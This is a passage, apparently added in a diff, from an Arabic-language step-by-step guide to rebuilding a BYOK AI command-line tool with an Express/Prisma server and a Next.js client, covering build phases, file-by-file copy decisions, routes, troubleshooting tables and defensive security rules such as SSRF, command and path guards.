+- متى أكتب من الصفر؟ فقط في الملفات التي قرارها افهم ثم اكتب مع نفس أسماء الدوال.
+- ماذا لو نسيت أمرا؟ ارجع للفهرس فهو المرجع الوحيد.
+- هل أكرر أمرا؟ لا. كل أمر مرة واحدة بالترتيب إلا أوامر التشغيل المتكررة.
+
+### 24.15 كيف تحافظ على اتجاه RTL أثناء القراءة
+
+- كل الشرح مكتوب بالعربية من اليمين لليسار داخل غلاف واحد.
+- كل كود وكل أمر تيرمينال داخل صندوق من اليسار لليمين حتى لا تنكسر المسارات.
+- إذا ظهر سطر مختلط فاقرأ المسار من اليسار لليمين والشرح من اليمين لليسار.
+- استخدم معاينة Markdown في VS Code لتظهر الاتجاهات صحيحة.
+
+### 24.16 خاتمة الدليل الموسع
+
+- ابدأ صباحا بمجلد جديد ولا تفتح الأساسي للتعديل.
+- نفذ المراحل بالترتيب من التحضير حتى النشر.
+- لكل ملف قرار واحد من البطاقات فطبقه حرفيا.
+- بعد كل مرحلة أكمل بطاقتها قبل المتابعة.
+- هذا الدليل مرجعك الوحيد فلا تشتت نفسك أثناء البناء.
+
+- نفذ الفحص اللغوي. إذا مر فالطبقة سليمة.
+- اقرأ كل حارس سطرا سطرا لتفهمه قبل المتابعة لأنك ستعتمد عليه في الحماية.
+
+
+### 24.17 جدول قرارات النسخ السريع
+
+| الملف أو المجلد | القرار | أين تقرأ البطاقة |
+| :--- | :--- | :--- |
+| إعدادات الحزمة | نسخة معدّلة | الفصل 18 بطاقة الحزمة |
+| حراس الأمان | نسخة معدّلة بنفس الحماية | بطاقة كل حارس |
+| مخطط القاعدة | نسخة معدّلة | بطاقة المخطط |
+| مسارات الخلفية | كتابة بنفس الأسماء | بطاقة المسارات |
+| متحكمات الخلفية | كتابة بنفس الدوال | بطاقة المتحكمات |
+| خدمات ومستودعات | كتابة بنفس العقود | بطاقة الخدمة |
+| محرك الأوامر | كتابة بنفس الهيكل | بطاقة المحرك |
+| صفحات الواجهة | كتابة بنفس المسارات | بطاقة الصفحات |
+| مكونات الواجهة | نسخة معدّلة غالبا | بطاقة المكوّن |
+| أنماط الواجهة | نسخة معدّلة | بطاقة الأنماط |
+| عقود الواجهة | كتابة مطابقة للخلفية | بطاقة العقود |
+| ملفات البيئة | قالب من المثال فقط | بطاقة الإعداد |
+| ملفات التثبيت | إعادة بناء لا نسخ | الفصل 19 الأوامر |
+| الأسرار الحقيقية | لا تنسخ أبدا | ملحق الفصل 18 |
+
+- الجدول يختصر لك قراءة البطاقة كاملة، لكن القرار النهائي في البطاقة نفسها.
+- عند أي تردد اكتب القرار في سجل الملف ثم انتقل، ولا تعيد التردد لاحقا.
+- تحقق: كل ملف مشروعك الجديد يملك قرارا واحدا مسجلا قبل كتابته.
+
+
+## 25. التفصيل الموسع لكل مرحلة (Phase Deep Dive)
+
+هذا الفصل يفصل كل مرحلة من المراحل الاثنتي عشرة في أقسام مستقلة بمحتوى عملي غير مكرر.
+
+### 25.1 المرحلة صفر: التحضير والفهم
+
+- الهدف: جهاز جاهز وعقل فاهم قبل لمس أي كود.
+- افهم فكرة BYOK: السيرفر للمصادقة والتخزين فقط ومفتاح الذكاء على جهاز المستخدم.
+- الخصوصية مطلقة لأن المحادثات لا تمر بخادم وسيط.
+- التكلفة صفر على صاحب السيرفر لأن كل مستخدم يستهلك مفتاحه.
+- السرعة قصوى لأن الاتصال مباشر مع المزود مع بث لحظي.
+- لا تنسخ أي ملف في هذه المرحلة. الفهم أولا.
+- سجل إصدارات أدواتك في ورقة جانبية للمقارنة عند الاختلاف.
+
+### 25.2 المرحلة الأولى: المجلدات والهيكل
+
+- المجلد الجديد باسم مختلف يمنع الخلط بين النسختين.
+- مجلدا server و client بنفس الأسماء يحافظ على توافق المسارات.
+- كل أوامر الخلفية تنفذ من داخل server.
+- لا تنشئ ملفات يدوية. الأوامر تولدها.
+- تحقق بالنظر: مجلدان فارغان فقط.
+
+### 25.3 المرحلة الثانية: الحزم ومعناها
+
+- حزم الخادم تبني واجهة API وتقرأ الإعدادات.
+- حزمة المصادقة تدير الجلسات وتدفق الجهاز.
+- حزم القاعدة تربط Prisma مع Postgres.
+- حزم الذكاء تتيح تعدد المزودين من نفس الكود.
+- حزم الطرفية تبني تجربة الأوامر التفاعلية.
+- أدوات التطوير تفحص اللغة وتشغل التحديث التلقائي.
+- انسخ من الأساسي حقول الاسم والنسخة والـ bin والـ scripts والـ engines فقط.
+
+### 25.4 المرحلة الثالثة: قاعدة البيانات
+
+- المخطط يؤخذ كاملا: المولدات والمصدر والموديلات والعلاقات والفهارس.
+- أي موديل ناقص يكسر الاستعلامات.
+- أي علاقة ناقصة تكسر الحذف المتتابع.
+- ملف .env الجديد من القالب وبقيمك فقط.
+- الترتيب: نسخ ثم توليد ثم دفع.
+- تحقق من لوحة القاعدة أن الجداول ظهرت.
+
+### 25.5 المرحلة الرابعة: الأمان والحراس
+
+- ملف البيئة يقرأ مرة واحدة ويتحقق عند الإقلاع.
+- ملف القاعدة يشارك عميلا واحدا.
+- ملف المصادقة يضبط GitHub والجهاز والجلسات.
+- حارس SSRF يمنع الشبكات الخاصة.
+- حارس الأوامر يرفض الأنماط المدمرة.
+- حارس المسارات يحبس العمل داخل المجلد.
+- اقرأ كل ملف سطرا سطرا لأنك ستثق به في الإنتاج.
+
+### 25.6 المرحلة الخامسة: واجهة API
+
+- ملف التجميع يملك كل المسارات تحت بادئة واحدة.
+- مسار الهوية يرد بغلاف نظيف.
+- مسارات المحادثات محمية ومحددة المعدل.
+- مسارات الجلسات تخدم الإعدادات دون كشف الرموز.
+- المتحكمات تتحقق ثم تستدعي الخدمات.
+
+### 25.7 المرحلة السادسة: محرك CLI
+
+- ملف الدخول يقرأ النسخة من الحزمة.
+- الإعدادات بطبقات: ملف المستخدم ثم البيئة ثم الافتراضي.
+- عميل API هو البوابة الوحيدة لكل نداء.
+- الأوامر تكتب بأسلوبك مع نفس الأسماء.
+- رابط السيرفر يتغير مرة واحدة عند النشر.
+
+### 25.8 المرحلة السابعة: محرك الذكاء
+
+- المصنع يحمل المزودات ديناميكيا.
+
+### 25.9 المرحلة الثامنة: الواجهة
+
+- الهيكل يولد بالأمر ولا ينسخ.
+- المكونات تولد بالأداة ولا تنسخ يدويا.
+- البيئة والعميل يتحققان عند أول استيراد.
+- الصفحات تنسخ ثم تخصص النصوص فقط.
+- التوجيه يعتمد على الرابطين العلنيين.
+- البناء يضمن صلاحية النشر.
+
+### 25.10 المرحلة التاسعة: التشغيل
+
+- الترتيب ثابت: سيرفر ثم واجهة ثم مساعد.
+- أي فشل يوقف التسلسل للإصلاح.
+- الفحص يحدد مصدر المشكلة بدقة.
+- المنافذ الافتراضية تتجنب التعارض.
+- الأوامر تجرب من النسخة الجديدة.
+
+### 25.11 المرحلة العاشرة: النشر
+
+- الالتزام الأول قبل أي ربط خارجي.
+- توحيد اسم الفرع يطابق توقع المنصات.
+- متغيرات السيرفر من لوحة المنصة.
+- رابطا الواجهة علنيان وقت البناء.
+- الروابط الثلاثة تشير لبعضها.
+- الدخول من المتصفح هو التحقق الحقيقي.
+
+### 25.12 المرحلة الحادية عشرة: حزمة npm
+
+- الدخول للسجل من داخل server.
+- رفع الرقم قبل كل نشر.
+- النشر العام للجميع.
+- التجربة كمستخدم نهائي تكشف التغليف.
+- الإعداد والفحص من المنشورة هو الاختبار الأخير.
+
+### 25.13 بعد المرحلة الحادية عشرة: دورة الصيانة الأسبوعية
+
+- افتح الجلسة الأسبوعية بفحص واحد شامل: فحص نوع ولغة وبناء وتشغيل، ولا تفتتح أي ميزة قبل نجاحه.
+- راجع سجل التغييرات واكتب ما تغيّر فعلا هذا الأسبوع بلغة عربية واحدة وسطر واحد لكل تغيير.
+- حدّث الإصدار بصيغة دلالة واحدة: تصحيح لأرقام PATCH، وميزة لأرقام MINOR، وكسر توافق لأرقام MAJOR.
+- جرّب التحديث على نسخة مجلد كاملة قبل المجلد الأصلي؛ المجلد الأصلي يبقى حصرا للقراءة.
+- شغّل اختبار الدخان في الفصل 23 على بيئة نظيفة مرة واحدة أسبوعيا لا شهريا.
+- انسخ احتياطية للقاعدة باسم تاريخ اليوم واحتفظ بآخر احتياطية صالحة فقط.
+- احذف المنتجات القديمة والملفات المؤقتة، وتأكد أن مجلد التثبيت يعاد بناؤه من الصفر.
+- سجّل وقت التشغيل الأول بعد التنظيف؛ إن ارتفع ارجع للأسبوع السابق وقارن.
+- إن ظهر خطأ جديد دوّنه في موسوعة الأخطاء في الفصل 31 قبل نسيان تفاصيله.
+- حدّث الجدول الزمني والمالك لكل ملف في ملف التوثيق إن تغيّر أحدهم.
+- تحقق: دورة الأسبوع كاملة تنتهي بجهاز يعمل وسجل تغييرات محدّث لا فراغا.
+
+
+## 26. التشريح التفصيلي لملفات السيرفر ملفا بملف (Server Deep Dive)
+
+هذا الفصل يشرح كل ملف في السيرفر: دوره، ماذا تنسخ منه، وما الأخطاء الشائعة عند نسخه.
+
+### 26.1 ملفات الجذر والإعداد
+
+- ملف package.json: الاسم والنسخة والـ bin والـ scripts والـ engines تنقل. الاعتماديات تثبت بالأوامر.
+- ملف tsconfig.json: الإعداد الصارم ينسخ. لا ترخي الصرامة وإلا تسربت أخطاء وقت التشغيل.
+- ملف tsconfig.build.json: يخرج إلى dist من src. لا تغير الجذر وإلا انكسرت الحزمة.
+- ملف tsconfig.scripts.json: يفحص سكربتات التثبيت. حافظ عليه لأن النشر يعتمد عليه.
+- ملف prisma.config.ts: يشير للمخطط والهجرات ورابط القاعدة. انسخه وبدل الرابط فقط.
+- ملف .env.example: القالب ينسخ كما هو. القيم الحقيقية تملأ في .env الجديد فقط.
+- ملف render.yaml: أوامر البناء والتشغيل والفحص تنسخ. المتغيرات تملأ من اللوحة.
+- ملف .npmignore: خط الدفاع الثاني للنشر. انسخه حتى لا تتسرب الأسرار.
+- ملف .gitignore: يمنع الأسرار والمبنيات. انسخه وتأكد أن .env محجوب.
+
+### 26.2 سكربتات التثبيت والبناء
+
+- سكربت postinstall: يولد عميل Prisma عند وجود المخطط ويسكت عند غيابه. انسخه كما هو.
+- سكربت prepare: يبني dist قبل التغليف العالمي. انسخه كما هو.
+- أي تعديل فيهما يكسر التثبيت العالمي بصمت. لا تضف اعتماديات جديدة فيهما.
+- تحقق: التثبيت المحلي يولد العميل ويبني دون أخطاء.
+
+### 26.3 نقطة الدخول وتركيب التطبيق
+
+- ملف index.ts: دورة الحياة فقط. يستمع للمنفذ ويغلق بنظافة عند الإشارات. انسخه.
+- ملف app.ts: الترتيب مقدس. الحماية ثم CORS ثم المصادقة قبل JSON ثم الحراس ثم المسارات ثم الأخطاء.
+- نقل سطر المصادقة تحت محلل JSON يكسر كل دخول. احفظ الترتيب.
+- حد الجسم 512kb يرفض الحمولات الكبيرة مبكرا. لا تكبره دون سبب.
+- مسار الصحة للفحص ومسار الجهاز للتحويل. انسخهما ولا تغير بادئتهما.
+
+### 26.4 طبقة lib الأساسية
+
+- ملف env.ts: يقرأ مرة واحدة ويجمع كل مشاكل الإعداد قبل الانهيار. انسخه وبدل القيم فقط.
+- ملف db.ts: عميل واحد مشترك مع تخزين عام للتطوير. انسخه ولا تنشئ عملاء متعددين.
+- ملف auth.ts: يضبط GitHub وتدفق الجهاز والجلسات عبر الرموز. انسخه وبدل المعرفات فقط.
+- ملف logger.ts: تسجيل موحد بمستويات. انسخه واستخدمه بدل console في السيرفر.
+- ملف api-error.ts: الغلاف الموحد والرموز الآلية. انسخه لأن الواجهة والـ CLI يقرآن code.
+- ملف validators.ts: كل الحدود والأنماط. أي تخفيف يفتح الباب لحمولات ضخمة.
+- ملف validation-helpers.ts: المفسرات الموحدة للجسم والاستعلام والمعاملات. انسخها.
+- ملف rate-limit.ts: نافذة ثابتة في الذاكرة. كاف لنسخة واحدة. عند التوسع استبدل المخزن.
+- ملف message-content.ts: الترميز المشترك بين السيرفر والـ CLI. أي اختلاف يكسر عرض الرسائل.
+- ملف text-sanitizer.ts: التنظيف والاقتطاع. انسخه لحماية السياق من الضخامة.
+
+### 26.5 الحراس الأمنيون الثلاثة
+
+- حارس SSRF: يفكك الرابط ويرفض الخاص والتدوير ويحدد المهلة والحجم. انسخه حرفا بحرف.
+- حارس الأوامر: يحلل السلسلة ويرفض المدمر قبل العرض. أي تخفيف يعرض الجهاز للخطر.
+- حارس المسارات: يحبس كل عملية داخل الجذر ويرفض الأسرار وgit والحزم. انسخه.
+- اختبر كل حارس بمحاولة اختراق متعمدة قبل الإنتاج للتأكد أنه يرفض.
+
+- الخدمات للقواعد والمستودعات لـ SQL فقط.
+- الترتيب في app ثابت ولا يتغير.
+
+### 26.6 طبقة HTTP: الوسطاء والمسارات والمتحكمات
+
+- ملف auth-context: نوع السياق المشترك بين الوسيط والمتحكمات. انسخه دون تغيير.
+- وسيط require-auth: يقبل الكوكيز للمتصفح والرمز للـ CLI. أي إسقاط لأحدهما يكسر جهة كاملة.
+- وسيط origin-guard: يحمي الكتابة بالكوكيز من التزوير. لا تعطله في الإنتاج.
+
+- وسيط security-headers: الترويسات الصارمة. انسخها ولا ترخيها.
+- حارس rate-limit-guard: يرمي 429 الموحدة عند التجاوز. انسخه مع حدوده.
+- ملف routes/index: يجمع الثلاثة تحت بادئة واحدة. انسخه.
+- مسارات الهوية ترد بغلاف نظيف دون حماية مسبقة لتمييز غير المسجل.
+- مسارات المحادثات محمية كلها بحدود منفصلة للقراءة والكتابة.
+- مسارات الجلسات تخدم الإعدادات دون كشف الرموز أبدا.
+- المتحكمات تتحقق ثم تستدعي الخدمات ثم تختار الحالة. لا SQL فيها.
+
+### 26.7 المستودعات والخدمات
+
+- مستودع المحادثات: كل استعلام مقيد بالمالك. الملكية في مكان واحد لا تتكرر.
+- مستودع الجلسات: القائمة والإبطال مع حماية الجلسة الحالية من الإبطال الذاتي.
+- خدمة المحادثات تملك العناوين التلقائية والترميز وتجميع النماذج.
+- خدمة الدردشة غلاف رفيع للأطوار حتى لا تتكرر المصادقة والبث.
+- لا تستدعي المستودع من المتحكم مباشرة. الطبقات ثابتة: متحكم ثم خدمة ثم مستودع.
+
+### 26.8 محرك CLI بالتفصيل
+
+- ملف main: يقرأ النسخة من الحزمة ويسجل الأوامر ويعرض المساعدة افتراضيا. انسخه.
+- إعدادات المستخدم بثلاث طبقات: الملف ثم البيئة ثم الافتراضي. لا تكسر الترتيب.
+- عميل API بمهلة 15 ثانية وغلاف خطأ موحد ورمز قاعدة مخبأ. انسخه.
+- منسق التاريخ يعرض نسبيا للتواريخ القريبة. انسخه.
+- أوامر setup و doctor و login و history و wakeUp تكتب بأسلوبك مع نفس الأسماء المصدرة.
+- سجل الأدوات مصدر واحد للحقيقة. أي أداة جديدة تضاف مرة واحدة فيه.
+- منتقي الأدوات مشترك بين الأطوار. إصلاحه يصلح الجميع.
+
+### 26.9 محرك الذكاء والأطوار بالتفصيل
+
+- المصنع يحمل المزود ديناميكيا ويتحقق من التصدير المتوقع. انسخ المنطق وافهمه.
+- الخدمة توحد البث والتوليد المهيكل والأخطاء القابلة للفهم والاحتياط عند الضغط.
+- سياق الجلسة يمنع تكرار المصادقة بين الأطوار. انسخه.
+- طور الخطة يختار الأدوات ثم يبث مع ملخصات قصيرة دون تكرار الخام.
+- طور الوكيل يولد التطبيق هيكليا ثم يكتب الملفات في الحبس ثم يعرض الخطوات.
+- العارض الموحد يمنع التسجيل المزدوج للعارض الطرفي.
+- الإعدادات المحلية والقوية تفصل الأدوات الآمنة عن التي تحتاج بوابة موافقة.
+
+- الخدمة توحد البث والتوليد وإعادة المحاولة.
+- الحرارة المنخفضة تعني استدعاءات دقيقة.
+- الخطوات الكافية تغطي استكشافا وتنفيذا وتحققا.
+- الأطوار تشترك في سياق الجلسة.
+- لا تغير أسماء الدوال المصدرة.
+
+### 26.10 جدول المسارات ومفاتيح الوصول
+
+| المسار | الطريقة | من يدخله | ما يعيده |
+| :--- | :--- | :--- | :--- |
+| /health | GET | الجميع بلا دخول | نص صحة بسيطا |
+| /api/auth/session | GET | الجلسة الحالية | بيانات الجلسة أو فراغا |
+| /api/auth/sign-in | POST | غير المسجل | جلسة جديدة |
+| /api/auth/sign-out | POST | المسجل | تأكيد خروج |
+| /api/conversations | GET | المسجل | قائمة المحادثات |
+| /api/conversations | POST | المسجل | محادثة جديدة |
+| /api/conversations/:id | GET | المسجل | محادثة واحدة |
+| /api/messages | POST | المسجل | رسالة محفوظة |
+| /api/ai/stream | POST | المسجل بخطوة سريعة | تدفق الرد |
+| /api/settings | GET وPOST | المسجل | إعداداته |
+| /api/admin/stats | GET | المدير فقط | إحصاءات مجمعة |
+
+- كل مسار في الجدول له ملف مسارات ومتحكم وخدمة مسجولة في جدول الملكية.
+- غياب صف يعني مسارا غير معلن؛ امنعه أو أعلنه في إصدار مقصود.
+- تحقق: افتح قائمة المسارات الفعلية وقارنها حرفيا مع هذا الجدول.
+
+
+## 27. التشريح التفصيلي للواجهة ملفا بملف (Client Deep Dive)
+
+هذا الفصل يشرح كل ملف في الواجهة: دوره، ماذا تنسخ منه، وكيف تخصصه دون كسر العقود.
+
+### 27.1 ملفات الجذر والإعداد
+
+- ملف package.json للواجهة: يثبت Next و React و Tailwind و shadcn والمصادقة و Three.js. يولد بالأمر ولا ينسخ.
+- ملف tsconfig: يولد مع الهيكل. لا ترخي الصرامة.
+- ملف next.config: يسمح بصور GitHub فقط. انسخ القاعدة وأضف نطاقاتك عند الحاجة.
+- ملف postcss: يولد مع Tailwind. لا تلمسه.
+- ملف .env.example: الرابطان العلنيان قالبا. القيم تملأ في .env.local فقط.
+- ملف components.json: يضبط shadcn. يولد بالأمر.
+- ملف eslint: يولد مع الهيكل. نفذه قبل كل بناء.
+
+### 27.2 الصفحات والمسارات
+
+- الصفحة الرئيسية: تعريفية تفاعلية. تتكوّن من Hero بخلفية Three.js، معاينة منتج، قسم أوضاع Plan/Agent/Chat، ميزات، مزوّدون بشعاراتهم، أمان، تثبيت، أوامر، ودعوة ختامية. انسخ البنية وخصص النصوص، واحتفظ بمنطق تنظيف Three.js كما هو.
+- صفحة الدخول: تسجل عبر GitHub بالعميل. انسخها وبدل الوجهة بعد الدخول.
+- صفحة الموافقة: تقرأ كود الجهاز من الرابط وتوافق عليه. انسخها ولا تغير أسماء المعاملات.
+- صفحة الجهاز: إدخال يدوي للكود عند الحاجة. انسخها.
+- لوحة التحكم: قائمة المحادثات مع البحث والحذف. انسخها وحافظ على عقود API.
+- صفحة التفاصيل: تعرض الرسائل وتحذف المحادثة. انسخها وخصص العرض فقط.
+- صفحتا الملف والضبط: الحساب والجلسات. انسخهما ولا تعرض الرموز أبدا.
+
+### 27.3 المكتبات والمكونات
+
+- ملف البيئة: يتحقق مرة واحدة ويخزن. انسخه وبدل الروابط فقط.
+- ملف عميل المصادقة: يربط بالسيرفر مع مكون الجهاز. انسخه.
+- ملف api: الجالب الموحد بالكوكيز وغلاف الخطأ. انسخه وحافظ على المسارات.
+- ملف المحادثات: تسميات الأوضاع ومعاينات البطاقات وتنسيق التواريخ. انسخه.
+- لا يوجد ملف utils: دالة `cn` تأتي من حزمة `cn` على npm وتُستورد مباشرة.
+- مكونات الهيكل واللوحة والبطاقات: انسخها وخصص النصوص.
+- مكونات ui: تولد بالأداة ولا تنسخ يدويا.
+- مكوّن ThreeHero: يحمّل three ديناميكياً، يرسم جسيمات وشبكة هيكلية، يوقف الرسم خارج الشاشة أو عند إخفاء التبويب، يحترم prefers-reduced-motion، ويحرر الهندسات والمواد والـ renderer عند الإزالة. لا تحذف التنظيف ولا ترفع سقف DPR بلا داع.
+- مكوّن HeroPreview: عرض ثابت (Server Component) لمحادثة خطة كاملة. لا يحتاج حالة ولا يستهلك JavaScript في المتصفح؛ لا تحوّله إلى Client Component بلا سبب.
+- مكوّن ModeShowcase: تبويبات ARIA (tablist/tab/tabpanel) مع تنقل بالأسهم وحالة محلية. لا تجعل التبويبات روابط لأنها تبدّل محتوى في الصفحة نفسها.
+- شعارات المزوّدين: ملفات SVG محلية في `public/icons`. تُعرض كخلفية CSS بدل `<img>`، وتُقلب الشعارات السوداء في الوضع الداكن عبر `dark:invert`. حافظ على أسماء الملفات نظيفة وبلا مسافات.
+
+### 27.4 عقود API بين الواجهة والسيرفر
+
+- القائمة ترد بالمصدرات مع أحدث رسالة للمعاينة.
+- التفاصيل ترد بالرسائل مرتبة تصاعديا.
+- الحذف يرد بعدد المحذوف.
+- الجلسات ترد دون رموز مع علامة الحالية.
+- أي تغيير في العقد يكسر الطرفين معا. عدلهما معا أو لا تعدل.
+
+### 27.5 أعراض عطل الملفات ودلالاتها في الواجهة
+
+| العَرَض المرئي في المتصفح | الملف الأول الذي تفحصه | الدلالة |
+| :--- | :--- | :--- |
+| صفحة بيضاء بلا أي خطأ واضح | ملف الجذر للواجهة أو مسار التوجيه | فشل في التحميل الأولي أو خطأ في الاستيراد |
+| شاشة التحميل تدور للأبد | ملف مصدر الحالة أو الخدمة | طلب شبكي معلق أو انتظار بلا انتهاء |
+| خطأ 404 على كل المسارات | ملف توجيه الصفحات | مسار مسجّل باسم خاطئ أو ناقص |
+| الرسالة تظهر مرتين | ملف مكوّن الرسائل | تكرار ربط الحالة بالمكوّن نفسه |
+| التصميم ينكسر بعد تحديث | ملف الأنماط العام | تغيّر اسم فئة دون تحديث المستهلكين |
+| البيانات قديمة دائما | ملف ذاكرة التخزين المؤقت | تخزين بلا تاريخ صلاحية |
+| زر الدخول لا يفعل شيئا | ملف نموذج الدخول | مستمع الحدث غير مرتبط أو شرط مسبق مانع |
+| الخطأ يظهر في الإنتاج فقط | ملف البيئة للواجهة | متغير بيئة عام غير معرّف عند البناء |
+| الصور لا تظهر أبدا | ملف إعداد الوسائط | مسار نسبي خاطئ أو حجم مرفوض |
+| تسريب الاتصال بعد الإغلاق | ملف إدارة الجلسة | بقاء مؤقت بدون تنظيف عند الخروج |
+| تأخر الاستجابة في اللحظات | ملف الخطاف المشترك | إعادة رسم في كل ضغطة دون تجميع |
+| تحذير أصفر عن الخصائص | ملف المكوّن المستقبِل | نوع قيم مخالف للنوع المتوقع |
+| فشل التحميل بعد النشر فقط | ملف بناء الواجهة | حجم الحزمة أو مورد خارجي غير متاح |
+| المسار يعمل محليا ويختفي على الخادم | ملف إعداد المسار الأساسي | قاعدة مسار غير مضبوطة للإنتاج |
+| الرسالة العربية تنقلب تلقائيا | ملف ترميز الصفحات | بيانات غير محدّدة الترميز |
+| تسريب خطأ كامل للمستخدم | ملف عرض الأخطاء | رسالة تقنية غير مغلّفة برسالة آمنة |
+| الواجهة تنسى لغتها بعد التحديث | ملف إعداد اللغة | قيمة محفوظة بلا سجل وقت |
+| إعادة التوجيه تدور بلا نهاية | ملف حارس المسار | شرط دخول يرفض الحالة المحفوظة |
+| المشهد ثلاثي الأبعاد يختفي بعد التنقل | ملف ThreeHero | إعادة تركيب المكوّن دون إعادة تهيئة WebGL |
+| استهلاك بطارية مرتفع في الخلفية | ملف ThreeHero | عدم إيقاف حلقة الرسم عند إخفاء التبويب |
+| الصفحة تتجمد عند تبديل السمة | ملف ThreeHero | مراقب سمة يعيد بناء المشهد بدل تعديل الشفافية |
+
+- القاعدة: افتح أولا آخر ملف في سجل المتصفح، ثم ارجع بخطوة واحدة لمالك الملف الذي يمسكه.
+- لا تعد كتابة الملف كاملا؛ عدّل الخطأ المذكور فقط لأن الكتابة الكاملة تخفي سببه.
+- تحقق: بعد الإصلاح أعد تحميل الصفحة ذاكرة نظيفة وتأكد أن العَرَض لا يعود.
+
+
+### 27.6 جدول المكونات ومسؤولياتها
+
+| المكوّن أو الملف | المسؤولية | لا يفعل |
+| :--- | :--- | :--- |
+| مكوّن المحادثة | يعرض الرسائل ويجمع النص | لا يخزّن الجلسة |
+| مكوّن الإدخال | يجمع النص ويرسله | لا يتحقق من الهوية |
+| مكوّن التذييل | يعرض الحالة والأوامر الثانوية | لا يستدعي الخلفية |
+| مكوّن ThreeHero | يرسم الخلفية ثلاثية الأبعاد وينظف مواردها | لا يعرض محتوى نصياً أو يلتقط النقرات |
+| مكوّن HeroPreview | يحاكي واجهة المحادثة والخطة | لا يتصل بالخادم |
+| مكوّن ModeShowcase | يبدّل شرح الأوضاع ومعايناتها | لا يغيّر وضع CLI الحقيقي |
+| شعارات المزوّدين | تميّز العلامات التجارية | لا تُستخدم كأزرار تفاعل |
+| صفحة الدخول | تدير خطوات الدخول ورسائل الخطأ | لا تخزّن المفاتيح |
+| صفحة الإعدادات | تعرض وتحفظ إعدادات المستخدم | لا تعيد تعريف العقود |
+| ملف العميل المشترك | يرسل الطلبات ويترجم الأخطاء | لا يعرف مسارات داخلية |
+| ملف الجلسة | يحفظ حالة الدخول ويعيد قراءتها | لا يحذف بيانات المحادثة |
+| ملف اللغة | يضبط الاتجاه والنصوص | لا يغيّر مسار الصفحات |
+| ملف الخطاف المشترك | يجمع الحالة المشتركة | لا يبني واجهة |
+| ملف الأنواع المشترك | يوحّد الأسماء بين الطرفين | لا يحمل منطقا |
+
+- المكوّن الذي يفعل مسؤوليتين يصعب تتبّع عطله؛ قسّمه قبل النمو.
+- تحقق: افتح كل مكون جديد وتأكد من عمود لا يفعل قبل التسليم.
+
+
+## 28. فهرس الأوامر المشروح أمرا بأمر (Command Index Explained)
+
+هذا الفصل يشرح كل أمر تيرمينال منفردا: ماذا يفعل، لماذا بهذا الترتيب، في أي مجلد، وما الخطأ الشائع فيه. الأوامر هنا للشرح فقط والتنفيذ من الصناديق الجاهزة.
+
+### 28.1 أوامر التحقق الأولى
+
+- أمر إصدار Node يثبت الجاهزية قبل أي تثبيت. الخطأ الشائع: إصدار قديم يكسر الحزم الحديثة.
+- أمر إصدار الحزم يثبت توافق المدير مع النسخة. لا تتجاوزه.
+- أمر إصدار Git يثبت جاهزية الرفع. ثبته الآن لا لاحقا.
+
+### 28.2 أوامر إنشاء الهيكل
+
+- أمر إنشاء المجلد الجديد يعزل عملك عن الأصل. لا تعمل داخل الأصل أبدا.
+- أمر الدخول للمجلد يضبط سياق كل ما بعده. تأكد أنك فيه قبل المتابعة.
+- أمر إنشاء المجلدين يحافظ على الهيكل المتوقع في الشرح.
+
+- أمر الدخول للسيرفر يضبط سياق التهيئة. كل ما بعده خاص بالخلفية.
+
+### 28.3 أوامر حزم السيرفر
+
+- أمر توليد الحزمة ينشئ ملفا فارغا تملؤه. لا تنسخ ملف الأساسي.
+- حزم الخادم والمصادقة والقاعدة والذكاء والطرفية تثبت على دفعات لقراءة الأخطاء.
+- أدوات التطوير تثبت كتطوير فقط حتى لا تتضخم الحزمة.
+
+- أي فشل في التثبيت يوقف التسلسل. أصلحه قبل المتابعة.
+
+### 28.4 أوامر الهياكل والقاعدة
+
+- أمر توليد الإعداد اللغوي يعطيك أساسا تعدله للصرامة.
+- أمر توليد Prisma يعطيك مجلدا تملؤه بالمخطط المنسوخ.
+- أمر توليد العميل يقرأ المخطط بعد نسخه. الترتيب مهم.
+- أمر الدفع ينشئ الجداول. تحقق من اللوحة.
+
+### 28.5 أوامر الفحص والبناء والتشغيل
+
+- الفحص اللغوي يكشف أخطاء النسخ قبل البناء. نفذه بعد كل مجموعة نسخ.
+- البناء يجمع إلى dist. لا ينجح إلا بمنسوخ سليم.
+- التشغيل يفتح المنفذ للتجربة. أغلق القديم قبل الجديد عند التعارض.
+- أوامر المساعد الأربعة تجرب من نسختك لا من الأساسي.
+
+### 28.6 أوامر الواجهة
+
+- أمر توليد Next يبني الهيكل المتوافق. لا تنسخ المجلد.
+- تثبيت المصادقة يربط المتصفح بالسيرفر.
+- تهيئة المكونات تبني نظام الواجهة. لا تنسخها يدويا.
+
+
+### 28.7 أوامر الرفع والنشر
+
+- التهيئة والجمع والالتزام تحفظ اللقطة الأولى.
+- توحيد الفرع يطابق توقع المنصات.
+- الربط بالمستودع يستبدل فيه الرابط برابطك.
+- الدفع يرفع نسختك أول مرة.
+- الدخول للسجل ورفع الرقم والنشر يتم من داخل server.
+- التثبيت العالمي من أي مكان هو الاختبار الأخير.
+
+## 29. دليل الأمان العملي الشامل (Security Playbook)
+
+هذا الفصل يجمع كل قواعد الأمان في مكان واحد مع ما تفعله عمليا في كل خطوة.
+
+### 29.1 أسرار البيئة
+
+- لا تنسخ ملف .env الحقيقي أبدا. أنشئ جديدا من القالب.
+- لا ترفع الأسرار إلى GitHub. تأكد أن ملف التجاهل يحجبها قبل أول التزام.
+- لا تنشر الأسرار إلى npm. تأكد أن ملف الحجب يمنعها قبل النشر.
+- لا تطبع الرموز في الطرفية أو السجلات. أي طباعة عابرة تسرب الجلسة.
+- غير أي سر انكشف فورا من لوحات المزودين لا من ملفاتك فقط.
+- مفاتيح الذكاء تبقى على أجهزة المستخدمين ولا تصل السيرفر أبدا.
+
+### 29.2 حماية الشبكة والعناوين
+
+- حارس SSRF يرفض الخاص والمحجوز والتدوير. لا ترخيه لتسهيل تجربة.
+- كل جلب خارجي بمهلة وحد حجم. الصفحات الضخمة ترفض قبل الذاكرة.
+- لا تفتح روابط مخمنة. المصدر الوحيد هو نتائج البحث أو المستخدم.
+- عناوين الصور والروابط تقيد بالنطاقات المعروفة.
+
+### 29.3 حماية الأوامر والملفات
+
+- حارس الأوامر يرفض المدمر قبل العرض. لا تلغيه.
+- كل أمر يعرض على المستخدم ويحتاج موافقة صريحة. الرفض يعني بديلا لا إعادة.
+- متغيرات الأسرار تحجب عن العمليات الفرعية حتى لا يطبعها أمر بريء.
+- حارس المسارات يحبس كل عملية داخل الجذر. أي خروج مرفوض.
+- مسارات الأسرار وgit والحزم مرفوضة للكتابة دائما.
+
+### 29.4 حماية API والجلسات
+
+- كل مسار محادثات محمي بالمالك. لا استعلام دون قيد المستخدم.
